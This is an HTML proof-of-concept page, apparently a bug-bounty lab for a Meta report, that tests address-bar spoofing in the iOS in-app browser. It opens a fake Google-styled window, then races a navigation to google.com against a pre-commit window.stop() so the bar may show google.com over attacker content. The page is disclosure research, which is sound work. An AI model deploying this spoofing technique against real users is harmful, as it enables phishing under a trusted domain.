@@ -1,0 +1,260 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>Lab Stop iOS — User-Activation + Stop Pra-Commit</title>
+<!--
+  AUTHORIZED RESEARCH PoC — laporan #1028403566843320
+  EKSPERIMEN KUNCI: satu-satunya perilaku bar yang belum terbukti adalah apakah bar
+  update SAAT TAP untuk navigasi user-activated (semua uji sebelumnya script-driven,
+  dan semuanya menunjukkan bar hanya update saat commit).
+  S0: baseline — tap → assign /csi tanpa stop. Amati bar SAAT TAP.
+  S1: tap → assign /csi + window.stop() @stopDelay (pra-commit) → kalau bar sempat
+      update saat tap dan TIDAK revert saat cancel → spoof. Kalau revert → tertutup.
+  S2: interstitial google.com/url?q= (commit google.com) + stop @300ms → dokumentasi
+      bar-model (bar=google.com bertahan dengan konten Google — bukan spoof).
+  Delay di-tuning dari diag_rtt.html (localStorage rtt_median).
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.tag{display:inline-block;font-size:10.5px;letter-spacing:.4px;color:var(--acc);border:1px solid var(--acc);border-radius:6px;padding:0 6px;margin-right:8px;vertical-align:1px}
+.btn small{display:block;color:var(--dim);font-size:clamp(11px,2.5vw,12.5px);margin-top:2px}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+textarea{width:100%;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;line-height:1.5}
+#notes{min-height:200px;margin:8px 0 4px}
+#copyout{min-height:140px;margin-top:10px;display:none}
+code{color:var(--info)}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>Lab Stop iOS</h1>
+  <p class="sub">Eksperimen kunci: <b>user-activation + stop pra-commit</b>. Jalankan <code>diag_rtt.html</code> dulu di browser yang sama agar delay ter-tuning otomatis.</p>
+
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Rekam layar SEBELUM tap. <b>S0</b>: tap area putih pada child — amati BAR PERSIS SAAT TAP (sebelum konten berubah).</li>
+    <li><b>S1</b>: tap area putih — stop cancel pra-commit; konten tetap fake. Amati bar: revert ke intanjelek atau TERTEMPEL google.com?</li>
+    <li>Kalau log "stop() TERKIRIM" tidak muncul setelah tap → delay terlalu panjang (commit lebih dulu): ulangi diag_rtt lalu S1 lagi.</li>
+    <li><b>S2</b>: dokumentasi bar-model (interstitial google.com + stop).</li>
+    <li>Salin log + isi templat.</li>
+  </ol>
+
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">S1 menang</span> — bar sempat google.com saat tap dan tetap google.com setelah stop-cancel, konten fake tetap tampil = bypass baru.</div>
+    <div><span class="l-warn">S1: bar revert</span> — bar user-activated juga commit-only → bar iOS sepenuhnya tertutup; bukti final untuk laporan.</div>
+    <div><span class="l-err">S1: tidak ada log stop()</span> — commit lebih cepat dari delay; kecilkan delay via diag_rtt / parameter ?d=.</div>
+    <div><span class="l-info">S0/S2</span> — baseline & dokumentasi kontras untuk laporan.</div>
+  </div>
+
+  <h2>Varian uji</h2>
+  <div id="variants"></div>
+
+  <div class="row">
+    <button class="btn" id="b-copy">Salin log</button>
+    <button class="btn" id="b-clear">Bersihkan log</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Templat catatan hasil (isi manual)</h2>
+  <textarea id="notes" spellcheck="false">
+LAPORAN #1028403566843320 - hasil LAB STOP iOS
+App/versi : [Instagram / Facebook] iOS [versi persis]
+Perangkat : [model] / iOS [versi persis]
+RTT median: ___ ms (dari diag_rtt) | stopDelay terpakai: ___ ms
+
+S0 baseline tap (tanpa stop): bar SAAT TAP: ___ | konten berubah saat: ___
+S1 tap + stop pra-commit     : bar SAAT TAP: ___ | bar SETELAH stop: ___ | konten: ___
+S2 interstitial + stop       : bar: ___ | konten: ___
+
+Kesimpulan :
+</textarea>
+  <div class="row">
+    <button class="btn" id="b-notes">Salin templat terisi</button>
+    <button class="btn" id="b-reset">Kembalikan templat</button>
+  </div>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML(d, plain) {
+  return '<div onclick="doTap(event)" style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;cursor:pointer;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — konten di bawah kendali attacker.</p>'
+    + '<p style="color:#b0b6bd;font-size:11px;">(tap di mana saja = assign /csi' + (plain ? ', TANPA stop' : ' + stop @' + d + 'ms') + ')</p>'
+    + '</div>'
+    + '<div style="position:fixed;left:0;right:0;bottom:0;background:#f1f1f1;color:#5f6368;font:11px Arial,sans-serif;padding:6px 8px;text-align:left;">'
+    + '<a href="#" onclick="doTapPlain(event);return false" style="color:#1a73e8;">A: baseline tanpa stop</a>'
+    + '</div>';
+}
+
+/* ===== infrastruktur log (opener & child berbagi localStorage) ===== */
+var t0 = Date.now();
+var logEl = null;
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('stoplog') || '[]') || []; } catch (e) { logs = []; }
+function save() { try { localStorage.setItem('stoplog', JSON.stringify(logs.slice(-500))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  if (!logEl) return;
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line); if (logs.length > 500) logs = logs.slice(-500);
+  save(); render(line);
+}
+
+function childParams() {
+  var m = ((location.search || '').match(/[?&]d=(\d+)/) || [])[1];
+  var rtt = parseInt(localStorage.getItem('rtt_median') || '0', 10);
+  var d = m ? parseInt(m, 10) : (rtt ? Math.max(30, rtt - 40) : 120);
+  var plain = (location.search || '').indexOf('mode=plain') !== -1;
+  return { d: d, plain: plain };
+}
+
+/* ===== fungsi child (dipanggil halaman fake) ===== */
+function doTap(e) {
+  if (e && e.stopPropagation) e.stopPropagation();
+  var p = childParams();
+  log('CHILD: TAP → assign /csi' + (p.plain ? ' (baseline, tanpa stop)' : ' + window.stop() @' + p.d + 'ms'), 'info');
+  location.assign('https://www.google.com/csi?t=' + Date.now());
+  if (!p.plain) {
+    setTimeout(function () {
+      window.stop();
+      log('CHILD: stop() TERKIRIM — halaman masih hidup = cancel PRA-COMMIT; konten tetap fake. BAR? (revert / tertempel google.com?)', 'warn');
+    }, p.d);
+  }
+}
+function doTapPlain(e) {
+  if (e && e.stopPropagation) e.stopPropagation();
+  if (e && e.preventDefault) e.preventDefault();
+  log('CHILD: TAP baseline (tanpa stop) → assign /csi', 'info');
+  location.assign('https://www.google.com/csi?t=' + Date.now());
+}
+
+if (location.search.indexOf('fake') !== -1) {
+  var p = childParams();
+  document.body.innerHTML = payloadHTML(p.d, p.plain);
+  document.title = 'Google';
+  log('CHILD fake aktif (mode=' + (p.plain ? 'plain' : 'stop@' + p.d + 'ms') + ')', 'warn');
+} else {
+
+/* ===== mode LAB (opener) ===== */
+logEl = document.getElementById('log');
+
+function getStopDelay() {
+  var rtt = parseInt(localStorage.getItem('rtt_median') || '0', 10);
+  return rtt ? Math.max(30, rtt - 40) : 120;
+}
+function openWin(url, label) {
+  var w;
+  try { w = window.open(url); } catch (e) { log(label + ' → open error: ' + e.name, 'err'); return null; }
+  if (!w) { log(label + ' → window.open NULL (popup diblokir)', 'err'); return null; }
+  return w;
+}
+function fakeSelfURL(mode) {
+  return location.origin + location.pathname + '?fake' + (mode ? '&' + mode : '');
+}
+
+function s0() {
+  log('S0 BASELINE: child fake (tanpa stop) → TAP area putih → amati BAR SAAT TAP', 'info');
+  if (openWin(fakeSelfURL('mode=plain'), 'S0')) log('S0 → di child: TAP area putih. Bar berubah ke google.com SAAT TAP (sebelum konten berubah)?', 'warn');
+}
+function s1() {
+  var d = getStopDelay();
+  log('S1 EKSPERIMEN KUNCI: child fake + stop pra-commit @' + d + 'ms (RTT median - 40)', 'info');
+  if (openWin(fakeSelfURL('d=' + d), 'S1')) log('S1 → TAP area putih: bar sempat google.com? setelah stop: revert atau TERTEMPEL? konten tetap fake?', 'warn');
+}
+function s2() {
+  var target = fakeSelfURL('');
+  var u = 'https://www.google.com/url?q=' + encodeURIComponent(target);
+  log('S2 DOKUMENTASI: interstitial google.com/url?q= → stop @300ms', 'info');
+  var w = openWin(u, 'S2');
+  if (!w) return;
+  setTimeout(function () {
+    try { w.stop(); log('S2: stop() @300ms — interstitial google.com bertahan (bar=google.com, konten Google sendiri — BUKAN spoof; dokumentasi bar-model + kontras laporan)', 'warn'); }
+    catch (e) { log('S2: stop error (interstitial mungkin sudah redirect)', 'warn'); }
+  }, 300);
+}
+
+var VARIANTS = [
+  { tag: 'BASE', title: 'S0 — Baseline tap (tanpa stop)', desc: 'Menguji: apakah bar update SAAT TAP (user-activated) sebelum commit. Semua uji sebelumnya script-driven.', fn: function(){ s0(); } },
+  { tag: 'KUNCI', title: 'S1 — Tap + stop pra-commit (eksperimen kunci)', desc: 'Tap → assign /csi → window.stop() @RTT-40ms. Bar sempat google.com lalu tertempel setelah cancel = bypass.', fn: function(){ s1(); } },
+  { tag: 'DOKU', title: 'S2 — Interstitial google.com/url?q= + stop', desc: 'Halaman google.com yang commit (interstitial redirect Google) dipertahankan via stop — dokumentasi bar-model.', fn: function(){ s2(); } }
+];
+
+var box = document.getElementById('variants');
+VARIANTS.forEach(function (v) {
+  var b = document.createElement('button');
+  b.className = 'btn';
+  b.innerHTML = '<span class="tag">' + v.tag + '</span>' + v.title + (v.desc ? '<small>' + v.desc + '</small>' : '');
+  b.addEventListener('click', function () {
+    try { v.fn(); } catch (e) { log(v.tag + ' → error: ' + e.name + ' (' + e.message + ')', 'err'); }
+  });
+  box.appendChild(b);
+});
+
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block'; ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(function () { log('Log tersalin', 'ok'); }, function () { log('Clipboard diblokir — salin manual', 'warn'); });
+  } else { log('Clipboard API tidak tersedia — salin manual', 'warn'); }
+});
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = []; save(); logEl.innerHTML = ''; log('Log dibersihkan', 'info');
+});
+var NOTES_DEFAULT = document.getElementById('notes').value;
+document.getElementById('b-notes').addEventListener('click', function () {
+  var txt = document.getElementById('notes').value;
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block'; ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(function () { log('Templat tersalin', 'ok'); }, function () { log('Clipboard diblokir — salin manual', 'warn'); });
+  } else { log('Clipboard API tidak tersedia — salin manual', 'warn'); }
+});
+document.getElementById('b-reset').addEventListener('click', function () {
+  document.getElementById('notes').value = NOTES_DEFAULT; log('Templat dikembalikan', 'info');
+});
+
+logs.forEach(render);
+log('Lab stop iOS dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('RTT median tersimpan: ' + (localStorage.getItem('rtt_median') || 'BELUM ADA — jalankan diag_rtt.html dulu!'), 'warn');
+log('Urutan: S0 → S1 (kunci) → S2. Rekam layar; amati BAR SAAT TAP.', 'info');
+
+}
+</script>
+</body>
+</html>
